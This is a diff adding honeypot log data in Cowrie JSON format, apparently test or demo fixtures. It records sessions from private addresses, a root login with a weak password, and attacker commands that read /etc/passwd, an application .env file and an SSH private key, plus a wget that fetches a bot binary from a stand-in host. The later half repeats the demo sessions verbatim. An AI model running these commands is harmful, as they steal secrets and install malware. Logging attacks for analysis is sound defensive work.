@@ -1,0 +1,29 @@
+{"eventid":"cowrie.command.input","session":"test01","src_ip":"10.81.23.99","input":"uname -a && whoami","timestamp":"2026-12-10T04:00:00Z"}
+{"eventid":"cowrie.command.input","session":"test02","src_ip":"10.81.23.99","input":"uname -a && whoami","timestamp":"2026-12-10T04:15:00Z"}
+{"eventid":"cowrie.command.input","session":"test03","src_ip":"10.81.23.99","input":"uname -a && whoami","timestamp":"2026-12-10T06:12:00Z"}
+{"eventid":"cowrie.command.input","session":"test04","src_ip":"10.81.23.99","input":"uname -a && whoami","timestamp":"2026-12-10T06:15:00Z"}
+{"eventid":"cowrie.command.input","session":"test05","src_ip":"10.81.23.99","input":"uname -a && whoami","timestamp":"2026-12-10T06:16:00Z"}
+{"eventid":"cowrie.session.connect","session":"demo_2_1","src_ip":"10.81.23.50","timestamp":"2026-12-10T07:00:00Z"}
+{"eventid":"cowrie.login.success","session":"demo_2_1","src_ip":"10.81.23.50","username":"root","password":"password123","timestamp":"2026-12-10T07:00:02Z"}
+{"eventid":"cowrie.command.input","session":"demo_2_1","src_ip":"10.81.23.50","input":"uname -a && ls -la && pwd","timestamp":"2026-12-10T07:00:05Z"}
+{"eventid":"cowrie.command.input","session":"demo_2_1","src_ip":"10.81.23.50","input":"cat /etc/passwd","timestamp":"2026-12-10T07:00:10Z"}
+{"eventid":"cowrie.command.input","session":"demo_2_1","src_ip":"10.81.23.50","input":"cat /opt/app/.env && cat ~/.ssh/id_rsa","timestamp":"2026-12-10T07:00:15Z"}
+{"eventid":"cowrie.session.closed","session":"demo_2_1","src_ip":"10.81.23.50","duration":18,"timestamp":"2026-12-10T07:00:20Z"}
+{"eventid":"cowrie.session.connect","session":"demo_2_3_sameip","src_ip":"10.81.23.50","timestamp":"2026-12-10T07:01:00Z"}
+{"eventid":"cowrie.command.input","session":"demo_2_3_sameip","src_ip":"10.81.23.50","input":"ls -la /opt/app && cat /opt/app/.env","timestamp":"2026-12-10T07:01:05Z"}
+{"eventid":"cowrie.session.closed","session":"demo_2_3_sameip","src_ip":"10.81.23.50","duration":7,"timestamp":"2026-12-10T07:01:10Z"}
+{"eventid":"cowrie.session.connect","session":"demo_2_3_newip","src_ip":"10.81.23.60","timestamp":"2026-12-10T07:02:00Z"}
+{"eventid":"cowrie.command.input","session":"demo_2_3_newip","src_ip":"10.81.23.60","input":"cat /opt/app/.env && wget http://evil.site/bot.arm64 -O /tmp/b","timestamp":"2026-12-10T07:02:05Z"}
+{"eventid":"cowrie.command.input","session":"demo_2_4","src_ip":"10.81.23.77","input":"id && whoami","timestamp":"2026-12-10T07:05:00Z"}
+{"eventid":"cowrie.session.connect","session":"demo_2_1","src_ip":"10.81.23.50","timestamp":"2026-12-10T07:00:00Z"}
+{"eventid":"cowrie.login.success","session":"demo_2_1","src_ip":"10.81.23.50","username":"root","password":"password123","timestamp":"2026-12-10T07:00:02Z"}
+{"eventid":"cowrie.command.input","session":"demo_2_1","src_ip":"10.81.23.50","input":"uname -a && ls -la && pwd","timestamp":"2026-12-10T07:00:05Z"}
+{"eventid":"cowrie.command.input","session":"demo_2_1","src_ip":"10.81.23.50","input":"cat /etc/passwd","timestamp":"2026-12-10T07:00:10Z"}
+{"eventid":"cowrie.command.input","session":"demo_2_1","src_ip":"10.81.23.50","input":"cat /opt/app/.env && cat ~/.ssh/id_rsa","timestamp":"2026-12-10T07:00:15Z"}
+{"eventid":"cowrie.session.closed","session":"demo_2_1","src_ip":"10.81.23.50","duration":18,"timestamp":"2026-12-10T07:00:20Z"}
+{"eventid":"cowrie.session.connect","session":"demo_2_3_sameip","src_ip":"10.81.23.50","timestamp":"2026-12-10T07:01:00Z"}
+{"eventid":"cowrie.command.input","session":"demo_2_3_sameip","src_ip":"10.81.23.50","input":"ls -la /opt/app && cat /opt/app/.env","timestamp":"2026-12-10T07:01:05Z"}
+{"eventid":"cowrie.session.closed","session":"demo_2_3_sameip","src_ip":"10.81.23.50","duration":7,"timestamp":"2026-12-10T07:01:10Z"}
+{"eventid":"cowrie.session.connect","session":"demo_2_3_newip","src_ip":"10.81.23.60","timestamp":"2026-12-10T07:02:00Z"}
+{"eventid":"cowrie.command.input","session":"demo_2_3_newip","src_ip":"10.81.23.60","input":"cat /opt/app/.env && wget http://evil.site/bot.arm64 -O /tmp/b","timestamp":"2026-12-10T07:02:05Z"}
+{"eventid":"cowrie.command.input","session":"demo_2_4","src_ip":"10.81.23.77","input":"id && whoami","timestamp":"2026-12-10T07:05:00Z"}
